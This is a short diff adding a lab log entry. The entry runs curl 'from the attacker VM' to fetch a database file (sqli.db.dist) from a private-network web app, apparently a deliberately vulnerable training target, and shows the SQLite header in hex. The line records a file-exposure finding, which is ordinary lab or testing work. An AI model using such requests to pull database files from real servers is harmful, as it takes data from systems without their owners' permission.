@@ -1,0 +1,4 @@
+$ curl -s http://192.168.122.1:4280/database/sqli.db.dist | head -c 16 | xxd
+# run from the attacker VM at 2026-12-16 22:47:52 +0500
+
+00000000: 5351 4c69 7465 2066 6f72 6d61 7420 3300  SQLite format 3.
